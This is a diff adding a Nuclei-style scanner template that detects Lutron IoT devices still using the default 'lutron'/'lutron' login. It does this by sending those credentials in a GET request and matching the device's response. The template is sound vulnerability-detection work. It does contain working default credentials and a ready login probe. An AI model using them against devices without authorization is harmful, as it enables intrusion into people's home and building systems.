@@ -1,0 +1,46 @@
+id: lutron-default-login
+name: Lutron - Default Account
+author: geeknik
+severity: critical
+description: Multiple Lutron devices contain a default login vulnerability. An attacker can obtain access to user accounts and access sensitive information, modify data, and/or execute unauthorized operations.
+tags:
+- default-login
+- lutron
+- iot
+- vuln
+- nuclei
+references:
+- https://www.lutron.com
+- https://vulners.com/openvas/OPENVAS:1361412562310113206
+info:
+  cwe-id: CWE-1391
+  cvss-score: 9.8
+  cvss-metrics: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H
+  imported-from: nuclei
+requests:
+- method: GET
+  path:
+  - /login?login={{username}}&password={{password}}
+  attack: pitchfork
+  payloads:
+    username:
+    - lutron
+    password:
+    - lutron
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: word
+    condition: and
+    words:
+    - LUTRON
+    - DeviceIP
+    - Get Database Info as XML
+  - type: word
+    part: header
+    words:
+    - text/html
+    case-insensitive: true
+  - type: status
+    status:
+    - 200
